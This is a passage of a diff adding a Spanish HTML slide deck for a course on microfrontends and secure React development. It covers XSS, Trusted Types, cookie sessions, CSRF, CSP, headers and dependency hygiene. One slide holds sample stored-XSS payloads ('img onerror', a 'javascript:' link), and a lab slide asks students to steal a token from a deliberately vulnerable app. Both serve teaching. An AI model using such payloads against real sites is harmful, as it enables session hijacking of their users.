estilos y estructura. No es una barrera de seguridad.</p>
+</section>
+
+<!-- 14 PRÁCTICA 1 -->
+<section class="slide" data-title="Práctica 1" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 4 · Microfrontends · Práctica guiada</span><h2 data-a="up">Portal con dos remotos</h2></div>
+<div class="row" style="gap:56px"><div class="col" style="flex:1.1 1 0"><div class="col" style="gap:20px" data-stagger="130" data-base="400" data-anim="left"><div class="step"><b>01</b><span>Levanta todo y entra como <b>ana</b>. Registra un pago: ¿qué callback recibió el host?</span></div><div class="step"><b>02</b><span>En la pestaña Red, busca de dónde llegan React y remoteEntry.js.</span></div><div class="step"><b>03</b><span>Detén pagos con el sitio abierto. Comprueba que Inicio y Reportes siguen funcionando.</span></div><div class="step"><b>04</b><span>Vuelve a levantarlo y usa Reintentar, sin recargar la página.</span></div><div class="step"><b>05</b><span>Publica pagos 1.4.0: cambia la versión y un texto, compila solo pagos, reinicia su proceso y recarga.</span></div><div class="step"><b>06</b><span>Agrega un campo opcional <b>total</b> al evento de reportes sin romper al host actual.</span></div></div></div><div class="col" style="flex:1 1 0"><div class="file" style="flex:1 1 0;min-width:0" data-a="right" data-d="400"><div class="name"><span>Terminal, desde portal/</span><span></span></div><pre class="code" data-base="500" style="font-size:25px;">
+npm run preparar     <span class="c"># instala con npm ci</span>
+npm run build
+npm start            <span class="c"># portal + 2 remotos</span>
+
+<span class="c"># en terminales separadas, para la práctica</span>
+npm run start:portal
+npm run start:pagos
+npm run start:reportes
+
+<span class="c"># pagos solo, sin el portal</span>
+npm run dev:pagos</pre></div><p class="note" data-a="up" data-d="1300">50 minutos, en grupos de tres: una persona por aplicación. Solo se ponen de acuerdo en el contrato.</p></div></div>
+</section>
+
+<!-- 15 ALIAS PELIGROSO -->
+<section class="slide" data-title="Alias peligroso" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">Un alias que ejecuta código</h2></div>
+<div class="row" style="gap:48px"><div class="col" style="flex:1 1 0;gap:26px" data-a="left" data-d="200"><label class="muted" for="xss-in" style="font-size:24px">Alias que escribe el usuario</label><input id="xss-in" class="search" style="font-size:26px" autocomplete="off" spellcheck="false">
+<div class="btns" id="xss-ej"><button class="btn" data-x="Bodega Ana">Normal</button><button class="btn" data-x="&lt;img src=x onerror=robar()&gt;">img + onerror</button><button class="btn" data-x="&lt;a href=&quot;javascript:robar()&quot;&gt;Premio&lt;/a&gt;">Enlace</button><button class="btn" data-x="&lt;b&gt;Bodega&lt;/b&gt; Ana">Solo formato</button></div>
+<div class="btns" id="xss-modo"><button class="btn mono" data-m="jsx">{alias}</button><button class="btn mono" data-m="html">dangerouslySetInnerHTML</button><button class="btn mono" data-m="san">+ DOMPurify</button></div>
+<p class="note">Quien guarda el alias no es quien sufre el ataque: el código corre en el navegador de cada persona que lo ve, con su sesión. Eso es un XSS almacenado.</p></div>
+<div class="card hl" style="flex:1 1 0;padding:36px;gap:24px" data-a="scale" data-d="400"><span class="tag">Lo que el navegador recibe</span><pre id="xss-dom" class="mono" style="margin:0;font-size:25px;line-height:1.5;white-space:pre-wrap;overflow-wrap:anywhere;min-height:120px"></pre><div id="xss-res" class="note" role="status" style="font-size:28px;min-height:150px"></div><span class="muted" style="font-size:22px;margin-top:auto">Simulación: aquí el HTML se analiza, pero nunca se ejecuta. El ataque real está en laboratorio/vulnerable.</span></div></div>
+</section>
+
+<!-- 16 XSS EN REACT -->
+<section class="slide" data-title="XSS en React" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">React escapa el texto. Estas puertas quedan abiertas</h2></div>
+<div class="tbl" data-a="up" data-d="300"><div style="grid-template-columns:.95fr 1fr 1.15fr"><span>Puerta</span><span>Qué hace React 19</span><span>Qué haces tú</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">{alias}</span></span><span>Lo inserta como texto, siempre</span><span>Nada más. Es la opción por defecto</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">dangerouslySetInnerHTML</span></span><span>Lo inserta tal cual</span><span>Evítalo. Si es HTML de un CMS, sanitiza con DOMPurify</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">ref.current.innerHTML = …</span></span><span>No interviene</span><span>No lo uses. Actívalo como error con Trusted Types</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">href="javascript:…"</span></span><span>Lo bloquea y lanza un error</span><span>Valida igual: http y https, nada más</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">href="https://banco-falso.pe"</span></span><span>Lo deja pasar: es una URL válida</span><span>Muestra el dominio, o usa una lista de permitidos</span></div><div style="grid-template-columns:.95fr 1fr 1.15fr"><span style=font-weight:600><span class="mono">&lt;script src={url}&gt;</span></span><span>Lo inserta</span><span>La URL nunca sale de datos del usuario</span></div></div><div class="row" style="flex:none" data-a="up" data-d="800"><pre class="code" data-base="900" style="font-size:24px;flex:1;padding:24px 32px">
+<span class="k">const</span> url = URL.<span class="f">parse</span>(texto)              <span class="c">// null si no es una URL</span>
+<span class="k">const</span> segura = url &amp;&amp; [<span class="s">'https:'</span>, <span class="s">'http:'</span>].<span class="f">includes</span>(url.protocol) ? url.href : null</pre></div>
+</section>
+
+<!-- 17 TRUSTED TYPES -->
+<section class="slide" data-title="Trusted Types" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">React 19.3: que el navegador exija HTML revisado</h2></div>
+<div class="row" style="gap:44px"><div class="col" style="flex:1.25 1 0"><div class="file" style="flex:none;min-width:0" data-a="left" data-d="200"><div class="name"><span>Cabecera</span><span></span></div><pre class="code" data-base="300" style="font-size:24px;">
+require-trusted-types-for <span class="s">'script'</span>;
+trusted-types portal-remotos dompurify angular</pre></div><div class="file" style="flex:1 1 0;min-width:0" data-a="left" data-d="500"><div class="name"><span>React</span><span></span></div><pre class="code" data-base="600" style="font-size:24px;">
+<span class="k">const</span> seguro = DOMPurify.<span class="f">sanitize</span>(html, {
+  USE_PROFILES: { html: true },
+  RETURN_TRUSTED_TYPE: true,
+})
+
+<span class="h">&lt;div</span> dangerouslySetInnerHTML={{ __html: seguro }} /&gt;
+
+<span class="c">// en cualquier otra parte del bundle:</span>
+el.innerHTML = <span class="s">'&lt;b&gt;hola&lt;/b&gt;'</span>   <span class="c">// TypeError</span></pre></div></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">El cambio</span><p class="soft t" style="margin-top:8px">Antes React convertía el valor a string y se perdía el tipo. Desde 19.3 lo entrega intacto.</p></div><div><span class="tag ">Para qué sirve</span><p class="soft t" style="margin-top:8px">Un <span class="mono">innerHTML</span> olvidado, tuyo o de una librería, falla en lugar de ejecutar código.</p></div><div><span class="tag a">También protege scripts</span><p class="soft t" style="margin-top:8px"><span class="mono">script.src</span> exige una política. La nuestra valida el origen del remoto.</p></div><div><span class="tag ">Soporte</span><p class="soft t" style="margin-top:8px">Baseline desde febrero de 2026. En navegadores antiguos la CSP lo ignora y DOMPurify sigue actuando.</p></div></div></div>
+</section>
+
+<!-- 18 DÓNDE VIVE LA SESIÓN -->
+<section class="slide" data-title="Dónde vive la sesión" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">¿Dónde guardas la sesión?</h2></div>
+<div class="btns" id="ses-op" data-a="up" data-d="200"><button class="btn" data-s="ls">localStorage</button><button class="btn" data-s="mem">Memoria</button><button class="btn" data-s="ck">Cookie HttpOnly</button></div>
+<div class="row" style="gap:44px"><div class="tbl" style="flex:1 1 0;align-self:flex-start" data-a="left" data-d="350" id="ses-t"></div><div class="card hl" style="flex:.9 1 0;padding:36px;gap:20px" data-a="scale" data-d="450"><span class="tag">Qué implica</span><p id="ses-p" role="status" style="font-size:32px;line-height:1.4;font-family:'Space Grotesk'"></p><pre id="ses-c" class="mono" style="margin:0;font-size:23px;line-height:1.55;white-space:pre-wrap;color:var(--soft)"></pre></div></div>
+<p class="note" data-a="up" data-d="800">HttpOnly evita que se lleven la sesión. No evita el XSS: el código inyectado todavía puede operar mientras la página está abierta.</p>
+</section>
+
+<!-- 19 SESIÓN SEGURA -->
+<section class="slide" data-title="Sesión segura" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">Una sesión que JavaScript no puede leer</h2></div>
+<div class="row" style="gap:44px;align-items:flex-start"><div class="col" style="gap:12px" data-a="scale" data-d="200"><video class="diagram" src="media/sesion-segura.webm" muted loop playsinline preload="auto" style="width:1220px;height:704px" aria-label="Secuencia: la API crea la sesión y la entrega en una cookie HttpOnly; cada solicitud la envía sola; una solicitud de otro sitio recibe 403"></video><a class="open-diagram" href="../diagramas/sesion-segura.html" target="_blank" rel="noopener">Abrir diagrama interactivo de Archify ↗</a></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">__Host-</span><p class="soft t" style="margin-top:8px">El navegador exige Secure, Path=/ y ningún Domain. Un subdominio no puede pisarla.</p></div><div><span class="tag ">Vencimiento</span><p class="soft t" style="margin-top:8px">5 minutos sin actividad, 30 como máximo. Lo aplica el servidor.</p></div><div><span class="tag a">Remotos</span><p class="soft t" style="margin-top:8px">Pagos llama a /api desde la página del host: la cookie viaja sin que nadie comparta un token.</p></div></div></div>
+</section>
+
+<!-- 20 CSRF Y CLICKJACKING -->
+<section class="slide" data-title="CSRF y clickjacking" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">La cookie viaja sola. Comprueba quién la envía</h2></div>
+<div class="row" style="gap:44px"><div class="file" style="flex:1.2 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>apps/servidor/src/seguridad.ts</span><span></span></div><pre class="code" data-base="300" style="font-size:25px;">
+<span class="k">export</span> <span class="k">function</span> <span class="f">antiCsrf</span>(origen) {
+  <span class="k">return</span> (req, res, next) =&gt; {
+    <span class="k">if</span> (SEGUROS.<span class="f">has</span>(req.method)) <span class="k">return</span> <span class="f">next</span>()
+
+    <span class="k">const</span> sitio = req.<span class="f">get</span>(<span class="s">'sec-fetch-site'</span>)
+    <span class="k">const</span> permitido = sitio
+      ? sitio === <span class="s">'same-origin'</span>
+      : req.<span class="f">get</span>(<span class="s">'origin'</span>) === origen
+
+    <span class="k">if</span> (permitido) <span class="k">return</span> <span class="f">next</span>()
+    res.<span class="f">status</span>(403).<span class="f">json</span>({ error:
+      <span class="s">'Solicitud de otro origen'</span> })
+  }
+}</pre></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">SameSite=Strict</span><p class="soft t" style="margin-top:8px">Primera capa. Un subdominio hermano cuenta como el mismo sitio, así que no alcanza sola.</p></div><div><span class="tag ">Sec-Fetch-Site</span><p class="soft t" style="margin-top:8px">La escribe el navegador. Una página atacante no puede falsificarla.</p></div><div><span class="tag ">Origin de respaldo</span><p class="soft t" style="margin-top:8px">Para navegadores sin Fetch Metadata. Si faltan las dos, se rechaza.</p></div><div><span class="tag r">GET no modifica datos</span><p class="soft t" style="margin-top:8px">Si un GET cambia algo, este control no lo cubre.</p></div><div><span class="tag a">Clickjacking</span><p class="soft t" style="margin-top:8px"><span class="mono">frame-ancestors 'none'</span> impide que otra página te incruste.</p></div></div></div>
+</section>
+
+<!-- 21 CSP EN VIVO -->
+<section class="slide" data-title="CSP en vivo" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">¿Qué deja pasar esta CSP?</h2></div>
+<pre class="code" data-base="250" style="font-size:23px;padding:24px 32px">
+default-src 'self';  script-src 'self' http://localhost:5301 http://localhost:5302;
+style-src 'self' http://localhost:5301 http://localhost:5302;  img-src 'self' data:;
+connect-src 'self' http://localhost:5301 http://localhost:5302;
+object-src 'none';  base-uri 'none';  form-action 'self';  frame-ancestors 'none'</pre>
+<div class="row" style="gap:44px"><div id="csp-op" class="col" style="flex:1.1 1 0;gap:12px" data-a="left" data-d="500"></div><div class="card hl" style="flex:1 1 0;padding:36px;gap:18px" data-a="scale" data-d="600"><span class="tag">Decisión del navegador</span><span id="csp-v" style="font-family:'Space Grotesk';font-size:48px;font-weight:700"></span><p id="csp-t" class="soft" role="status" style="font-size:27px;line-height:1.45"></p><p class="muted" style="margin-top:auto;font-size:23px;line-height:1.45">Publícala primero con Content-Security-Policy-Report-Only y mira qué se rompe.</p></div></div>
+</section>
+
+<!-- 22 MÁS CABECERAS -->
+<section class="slide" data-title="Más cabeceras" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">Cinco cabeceras que van siempre</h2></div>
+<div class="tbl" data-a="up" data-d="300"><div style="grid-template-columns:1.35fr 1fr"><span>Cabecera</span><span>Qué evita</span></div><div style="grid-template-columns:1.35fr 1fr"><span style=font-weight:600><span class="mono">Content-Security-Policy: … frame-ancestors 'none'</span></span><span>Scripts de otros orígenes y que te incrusten en otra página</span></div><div style="grid-template-columns:1.35fr 1fr"><span style=font-weight:600><span class="mono">Strict-Transport-Security: max-age=31536000; includeSubDomains</span></span><span>Que alguien baje la conexión a HTTP</span></div><div style="grid-template-columns:1.35fr 1fr"><span style=font-weight:600><span class="mono">X-Content-Type-Options: nosniff</span></span><span>Que un archivo subido se interprete como script</span></div><div style="grid-template-columns:1.35fr 1fr"><span style=font-weight:600><span class="mono">Referrer-Policy: strict-origin-when-cross-origin</span></span><span>Que la ruta y sus parámetros lleguen a otros sitios</span></div><div style="grid-template-columns:1.35fr 1fr"><span style=font-weight:600><span class="mono">Permissions-Policy: camera=(), geolocation=()</span></span><span>Que un script pida cámara o ubicación</span></div></div><div class="grid2" data-stagger="150" data-base="800" data-anim="up"><p class="note"><b>Evita <span class="mono">unsafe-inline</span> en script-src.</b> Permite justo lo que inyecta un XSS. Si necesitas un script en línea, usa un nonce por respuesta.</p><p class="note"><b>HSTS se recuerda un año.</b> Antes de incluir subdominios, confirma que todos tengan HTTPS.</p></div>
+</section>
+
+<!-- 23 EL SERVIDOR DECIDE -->
+<section class="slide" data-title="El servidor decide" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">Ocultar el botón no es autorizar</h2></div>
+<div class="row" style="gap:36px"><div class="file" style="flex:1 1 0;min-width:0" data-a="left" data-d="200"><div class="name"><span>Remoto de pagos</span><span>cliente</span></div><pre class="code" data-base="300" style="font-size:25px;">
+<span class="c">// comodidad para el usuario</span>
+{sesion.rol === <span class="s">'supervisor'</span> &amp;&amp; (
+  <span class="h">&lt;button</span> onClick={() =&gt; <span class="f">anular</span>(p.id)}&gt;
+    Anular
+  <span class="h">&lt;/button</span>&gt;
+)}</pre></div><div class="file" style="flex:1 1 0;min-width:0" data-a="right" data-d="500"><div class="name"><span>API</span><span>servidor</span></div><pre class="code" data-base="600" style="font-size:25px;">
+<span class="c">// la decisión</span>
+app.<span class="f">post</span>(<span class="s">'/api/pagos/:id/anular'</span>,
+  <span class="f">exigirRol</span>(<span class="s">'supervisor'</span>),
+  (req, res) =&gt; {
+    <span class="c">// solo pagos de SU comercio</span>
+    <span class="k">const</span> pago = <span class="f">buscar</span>(req.params.id,
+      <span class="f">sesionDe</span>(res).comercioId)
+    <span class="k">if</span> (!pago) <span class="k">return</span> res.<span class="f">sendStatus</span>(404)
+    …
+  })</pre></div></div><div class="grid4" data-stagger="120" data-base="1200" data-anim="up"><p class="note"><b>Rol:</b> ana recibe 403 aunque use curl.</p><p class="note"><b>Dueño:</b> el comercio sale de la sesión, no del cuerpo.</p><p class="note"><b>Datos:</b> el monto se valida otra vez en la API.</p><p class="note"><b>Secretos:</b> todo lo que está en el bundle es público.</p></div>
+</section>
+
+<!-- 24 DEPENDENCIAS -->
+<section class="slide" data-title="Dependencias" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro</span><h2 data-a="up">Tus dependencias también son tu código</h2></div>
+<div class="row" style="gap:44px"><div class="col" style="flex:1.1 1 0"><div class="file" style="flex:none;min-width:0" data-a="left" data-d="200"><div class="name"><span>.npmrc</span><span>npm 11</span></div><pre class="code" data-base="300" style="font-size:24px;">
+<span class="c"># no instala versiones de menos de 3 días</span>
+min-release-age=3
+<span class="c"># falla si hay scripts de instalación sin revisar</span>
+strict-allow-scripts=true
+save-exact=true</pre></div><div class="file" style="flex:none;min-width:0" data-a="left" data-d="600"><div class="name"><span>En CI y al revisar</span><span></span></div><pre class="code" data-base="700" style="font-size:23px;">
+npm ci                         <span class="c"># respeta el lockfile</span>
+npm audit --audit-level=high
+npm install-scripts ls         <span class="c"># scripts por revisar</span>
+npm deny-scripts esbuild       <span class="c"># queda en package.json</span></pre></div><p class="note" data-a="up" data-d="1200">Un remoto también es una dependencia. Se fija por versión y se publica con el mismo cuidado.</p></div><div class="col" style="flex:1 1 0;gap:28px" data-stagger="180" data-base="500" data-anim="right"><div><span class="tag ">Por qué esperar unos días</span><p class="soft t" style="margin-top:8px">Muchos paquetes comprometidos se detectan y retiran en horas.</p></div><div><span class="tag r">Límite de npm audit</span><p class="soft t" style="margin-top:8px">Solo conoce fallas ya publicadas. No detecta un paquete malicioso nuevo.</p></div><div><span class="tag a">CVE-2025-55182</span><p class="soft t" style="margin-top:8px">Ejecución remota de código, CVSS 10, en React Server Components 19.0 a 19.2.0. Se corrigió en 19.0.1, 19.1.2 y 19.2.1.</p></div><div><span class="tag ">¿Nos afecta?</span><p class="soft t" style="margin-top:8px">Este portal es una SPA y no usa Server Components. Si usas Next.js, revisa tu versión hoy.</p></div><div><span class="tag ">OWASP Top 10: 2025</span><p class="soft t" style="margin-top:8px">Fallas en la cadena de suministro ocupa el puesto A03.</p></div></div></div>
+</section>
+
+<!-- 25 REMOTOS SEGUROS -->
+<section class="slide" data-title="Remotos seguros" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Temas 4 y 5 · Todo junto</span><h2 data-a="up">Un remoto ejecuta código con tus permisos</h2></div>
+<div class="tbl" data-a="up" data-d="300"><div style="grid-template-columns:.5fr 1.15fr 1fr"><span>Capa</span><span>Control en el proyecto</span><span>Qué detiene</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Configuración</span><span><span class="mono">validarRemoto()</span>: origen exacto y versión en la URL</span><span>Un remotos.json alterado que apunta a otro dominio</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Navegador</span><span><span class="mono">script-src</span> con los mismos dos orígenes</span><span>Lo mismo, aunque alguien se salte la validación</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Trusted Types</span><span>La política <span class="mono">portal-remotos</span> crea las URLs de script</span><span>Un script.src armado en otra parte del código</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Integridad</span><span>SRI sha384 en reportes (main.js)</span><span>Un archivo modificado en el CDN</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Sesión</span><span>Cookie HttpOnly y contrato sin token</span><span>Que un remoto comprometido se lleve la sesión</span></div><div style="grid-template-columns:.5fr 1.15fr 1fr"><span style=font-weight:600>Servidor</span><span>Rol, dueño y validación en la API</span><span>Que un remoto haga más que el usuario</span></div></div><p class="note" data-a="up" data-d="900"><b>Lo que falta cubrir:</b> el SRI protege reportes porque es un solo archivo. remoteEntry.js importa más chunks, y un hash de la entrada no los cubre. Por eso importa quién puede publicar en ese CDN.</p>
+</section>
+
+<!-- 26 PRÁCTICA 2 -->
+<section class="slide" data-title="Práctica 2" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Tema 5 · Desarrollo seguro · Práctica guiada</span><h2 data-a="up">Audita una app vulnerable</h2></div>
+<div class="row" style="gap:56px"><div class="col" style="flex:1.15 1 0"><div class="col" style="gap:20px" data-stagger="130" data-base="400" data-anim="left"><div class="step"><b>01</b><span><b>Ataca:</b> guarda un alias que lea el token y muéstralo en el título.</span></div><div class="step"><b>02</b><span><b>XSS:</b> pinta el alias como texto y valida la web.</span></div><div class="step"><b>03</b><span><b>Sesión:</b> pasa el token a una cookie HttpOnly.</span></div><div class="step"><b>04</b><span><b>CSRF:</b> ahora la cookie viaja sola. Bloquea la página atacante.</span></div><div class="step"><b>05</b><span><b>Cabeceras:</b> agrega CSP, HSTS, nosniff y frame-ancestors.</span></div><div class="step"><b>06</b><span><b>Servidor:</b> rol para eliminar clientes y montos válidos.</span></div><div class="step"><b>07</b><span><b>Limpieza:</b> llave en el bundle, console.log y npm audit.</span></div></div></div><div class="col" style="flex:1 1 0"><div class="file" style="flex:1 1 0;min-width:0" data-a="right" data-d="400"><div class="name"><span>Terminal, desde laboratorio/</span><span></span></div><pre class="code" data-base="500" style="font-size:26px;">
+cd vulnerable &amp;&amp; npm ci &amp;&amp; npm start
+
+<span class="c"># en otra terminal, tu avance</span>
+node verificar.mjs vulnerable
+<span class="c"># 0 de 13  →  13 de 13</span>
+
+<span class="c"># la página atacante</span>
+node atacante/servidor.js</pre></div><p class="note" data-a="up" data-d="1200">70 minutos, en parejas. Uno ataca y el otro corrige; cambian en cada paso. La solución está en <span class="mono">solucion/</span>.</p><p class="note" data-a="up" data-d="1400" style="border:2px solid var(--amber)">Estas técnicas se prueban solo aquí, en tu máquina, o donde tengas permiso por escrito.</p></div></div>
+</section>
+
+<!-- 27 CHECKLIST DE PR -->
+<section class="slide" data-title="Checklist de PR" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Temas 4 y 5 · Para llevarte</span><h2 data-a="up">Antes de aprobar un PR</h2></div>
+<div class="grid3" style="flex:1" data-stagger="100" data-base="250" data-anim="up"><div class="card am"><h3 style="font-size:34px;color:var(--amber)">Datos en pantalla</h3><p class="soft" style="font-size:30px;line-height:1.45">Sin innerHTML ni dangerouslySetInnerHTML sin sanitizar. Las URLs del usuario pasan por urlSegura.</p></div><div class="card am"><h3 style="font-size:34px;color:var(--amber)">Sesión y datos</h3><p class="soft" style="font-size:30px;line-height:1.45">Ningún token en localStorage, URL, props ni logs. Ningún secreto en el bundle.</p></div><div class="card am"><h3 style="font-size:34px;color:var(--amber)">Servidor</h3><p class="soft" style="font-size:30px;line-height:1.45">Cada endpoint nuevo valida entrada, rol y dueño. Hay una prueba del 403.</p></div><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Remotos</h3><p class="soft" style="font-size:30px;line-height:1.45">Origen en la lista y en la CSP. URL con versión. Límite de error y prueba de caída.</p></div><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Contrato</h3><p class="soft" style="font-size:30px;line-height:1.45">Los cambios son compatibles o suben la versión mayor. El remoto no lee el store del host.</p></div><div class="card "><h3 style="font-size:34px;color:var(--cyan)">Dependencias</h3><p class="soft" style="font-size:30px;line-height:1.45">¿Hace falta? ¿Trae scripts de instalación? Lockfile incluido y npm audit limpio.</p></div></div>
+</section>
+
+<!-- QUIZ -->
+<section class="slide" id="quiz" data-title="Quiz">
+  <div style="display:flex;justify-content:space-between;align-items:flex-end;gap:32px">
+
+    <div class="head"><span class="eyebrow" data-a="fade">Quiz rápido · pregunta <span id="qz-n">1</span> de <span id="qz-t">4</span></span><h2 id="qz-q" style="font-size:60px;letter-spacing:-1.5px;max-width:1400px" data-a="up"></h2></div>
+    <span id="qz-pts" style="font-family:'Space Grotesk';font-size:40px;color:var(--amber);display:inline-block" data-a="pop" data-d="300">0 pts</span>
+  </div>
+  <div class="row" style="gap:48px">
+    <pre id="qz-code" class="code" style="flex:1 1 0;font-size:30px;padding:36px" data-a="left" data-d="300"></pre>
+    <div class="col" style="flex:1 1 0;gap:20px">
+      <div id="qz-opts" class="col" style="gap:20px" data-a="right" data-d="450"></div>
+      <div id="qz-res" hidden style="display:flex;flex-direction:column;gap:20px">
+        <div style="padding:28px;background:var(--surface);border-radius:18px;display:flex;flex-direction:column;gap:12px">
+          <span id="qz-ver" style="font-family:'Space Grotesk';font-size:36px;font-weight:700"></span>
+          <p id="qz-exp" class="soft" style="font-size:25px;line-height:1.45"></p>
+        </div>
+        <button type="button" id="qz-next" class="btn primary" style="align-self:flex-start;font-size:28px">Siguiente pregunta</button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- 29 RETO Y CIERRE -->
+<section class="slide" data-title="Reto y cierre" style="padding:72px 120px;gap:36px;">
+<div class="head"><span class="eyebrow" data-a="fade">Reto para practicar</span><h2 data-a="up">Un tercer remoto: Notificaciones</h2></div>
+<div class="row" style="gap:72px"><div class="col" style="flex:1.1 1 0;gap:32px"><div class="col" style="gap:20px" data-stagger="130" data-base="400" data-anim="left"><div class="step"><b>01</b><span>Crea el remoto y define primero su contrato.</span></div><div class="step"><b>02</b><span>Regístralo en remotos.json, en la lista de orígenes y en la CSP.</span></div><div class="step"><b>03</b><span>El mensaje puede traer HTML del CMS: sanitízalo.</span></div><div class="step"><b>04</b><span>Prueba la caída, el reintento y un 403 de la API.</span></div><div class="step"><b>05</b><span>Extra: escribe qué cambiarías si ese equipo fuera un proveedor externo.</span></div></div></div><div class="col" style="flex:.9 1 0;gap:28px"><div class="card" style="padding:36px;gap:18px" data-a="right" data-d="800"><span class="muted" style="font-size:25px">Para llevarte</span><p style="font-family:'Space Grotesk';font-size:36px;line-height:1.3">Separa equipos, comparte contratos.</p><p style="font-family:'Space Grotesk';font-size:36px;line-height:1.3;color:var(--cyan)">El cliente muestra, el servidor decide.</p></div>
+<div class="card" style="padding:36px;gap:12px;font-size:24px" data-a="right" data-d="1000"><span class="muted" style="font-size:25px">Documentación</span><a href="https://react.dev/blog/2026/09/09/react-19-3" target="_blank" rel="noopener">React 19.3</a><a href="https://github.com/module-federation/vite" target="_blank" rel="noopener">Module Federation para Vite</a><a href="https://module-federation.io/guide/runtime/runtime-api" target="_blank" rel="noopener">Module Federation: API de runtime</a><a href="https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API" target="_blank" rel="noopener">MDN: Trusted Types</a><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP: prevención de XSS</a><a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP: prevención de CSRF</a></div><span style="font-family:'Space Grotesk';font-size:56px;font-weight:700" data-a="pop" data-d="1300">¿Preguntas?</span></div></div>
+</section>
+
+</main>
+</div>
+
+<nav id="hud" aria-label="Navegación de diapositivas">
+  <button type="button" id="prev" aria-label="Diapositiva anterior">←</button>
+  <button type="button" id="next" aria-label="Diapositiva siguiente">→</button>
+  <button type="button" id="full" aria-label="Pantalla completa">⛶</button>
+  <span>← → navegar · F pantalla completa · R repetir animación</span>
+  <span id="count">1 / 29</span>
+</nav>
+
+<script>
+(function(){
+  document.querySelectorAll('[data-d]').forEach(function(el){ el.style.setProperty('--d', el.getAttribute('data-d')); });
+
+  var slides = Array.prototype.slice.call(document.querySelectorAll('.slide'));
+  var stage = document.getElementById('stage');
+  var current = -1;
+
+  function fit(){
+    var s = Math.min(window.innerWidth/1920, window.innerHeight/1080);
+    stage.style.transform = 'translate(-50%,-50%) scale(' + s + ')';
+  }
+  window.addEventListener('resize', fit); fit();
+
+  /* delays escalonados */
+  document.querySelectorAll('[data-stagger]').forEach(function(box){
+    var step = +box.getAttribute('data-stagger'), base = +(box.getAttribute('data-base')||0);
+    var anim = box.getAttribute('data-anim') || 'up';
+    Array.prototype.forEach.call(box.children, function(ch, i){
+      if(!ch.hasAttribute('data-a')) ch.setAttribute('data-a', anim);
+      ch.style.setProperty('--d', base + i*step);
+    });
+  });
+
+  /* código línea por línea */
+  document.querySelectorAll('pre.code').forEach(function(pre){
+    if(pre.id === 'qz-code') return;
+    var html = pre.innerHTML.replace(/^\n/, '');
+    var base = +(pre.getAttribute('data-base')||300), step = +(pre.getAttribute('data-step')||70);
+    pre.innerHTML = html.split('\n').map(function(l,i){
+      return '<span class="ln" style="--d:' + (base + i*step) + '">' + (l || ' ') + '</span>';
+    }).join('\n');
+  });
+
+  function restart(el){ el.classList.remove('active'); void el.offsetWidth; el.classList.add('active'); }
+
+  function go(n, force){
+    n = Math.max(0, Math.min(slides.length-1, n));
+    if(n === current && !force) return;
+    slides.forEach(function(s,i){
+      s.classList.toggle('prev', i < n);
+      s.setAttribute('aria-hidden', i === n ? 'false' : 'true');
+      if(i !== n){ s.classList.remove('active'); s.querySelectorAll('video').forEach(function(v){ v.pause(); }); }
+    });
+    var s = slides[n];
+    restart(s);
+    s.querySelectorAll('video').forEach(function(v){ try{ v.currentTime = 0; }catch(e){} var p = v.play(); if(p && p.catch) p.catch(function(){}); });
+    current = n;
+    document.getElementById('count').textContent = (n+1) + ' / ' + slides.length;
+    document.getElementById('progress').style.width = ((n+1)/slides.length*100) + '%';
+    document.title = s.getAttribute('data-title') + ' · Microfrontends y seguridad';
